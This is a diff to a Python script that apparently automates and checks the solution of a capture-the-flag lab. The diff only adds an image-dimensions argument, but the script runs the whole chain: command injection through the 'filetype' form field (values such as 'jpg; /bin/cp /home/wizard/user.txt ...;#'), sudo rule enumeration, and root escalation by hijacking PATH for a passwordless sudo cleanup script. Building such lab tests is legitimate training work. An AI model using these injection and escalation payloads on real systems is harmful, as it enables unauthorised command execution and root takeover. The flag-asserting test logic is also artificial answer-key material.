@@ -27,11 +27,11 @@ def request(path, body=None, auth=False, timeout=15):
         return error.code, error.headers, error.read()
 
 
-def submit(filetype):
+def submit(filetype, dimensions):
     body = urllib.parse.urlencode({
         "photo": "voicu-apostol-MWER49YaD-M-unsplash.jpg",
         "filetype": filetype,
-        "dimensions": "300x200",
+        "dimensions": dimensions,
     }).encode()
     return request("/printer", body=body, auth=True, timeout=20)
 
@@ -52,20 +52,20 @@ status, _, page = request("/printer", auth=True)
 assert status == 200 and b"Select an image" in page and b"voicu-apostol" in page
 print("PASS: public reconnaissance -> JavaScript credential clue -> protected printer page", flush=True)
 
-status, headers, image = submit("jpg")
+status, headers, image = submit("jpg", "300x200")
 assert status == 200 and headers.get("Content-Type", "").startswith("image/jpeg")
 assert image.startswith(b"\xff\xd8"), "Normal ImageMagick conversion did not return JPEG"
 print("PASS: normal printer request executes real ImageMagick conversion", flush=True)
 
 # The value passes the application's prefix check, then reaches system() as shell syntax.
-submit("jpg; /bin/cp /home/wizard/user.txt public/ui_images/user-proof.txt;#")
+submit("jpg; /bin/cp /home/wizard/user.txt public/ui_images/user-proof.txt;#", "600x400")
 status, _, user_proof = request("/ui_images/user-proof.txt")
 assert status == 200 and EXPECTED_USER_FLAG.encode() in user_proof, (
     "The command-injection path did not expose the exact per-instance User Flag"
 )
 print("PASS: filetype command injection executes as wizard and returns exact User Flag", flush=True)
 
-submit("jpg; sudo -n -l > public/ui_images/sudo-rules.txt 2>&1;#")
+submit("jpg; sudo -n -l > public/ui_images/sudo-rules.txt 2>&1;#", "1000x1500")
 status, _, sudo_rules = request("/ui_images/sudo-rules.txt")
 assert status == 200 and b"/opt/cleanup.sh" in sudo_rules and b"NOPASSWD" in sudo_rules, (
     "The expected passwordless cleanup-script sudo rule is missing: " + repr(sudo_rules[:500])
@@ -80,7 +80,7 @@ root_payload = (
     "sudo -n PATH=/home/wizard/photobomb:/usr/bin:/bin /opt/cleanup.sh "
     "> /home/wizard/photobomb/public/ui_images/sudo-output.txt 2>&1;#"
 )
-submit(root_payload)
+submit(root_payload, "150x100")
 status, _, root_proof = request("/ui_images/root-proof.txt")
 if status != 200 or b"uid=0(root)" not in root_proof:
     debug_status, _, debug = request("/ui_images/sudo-output.txt")
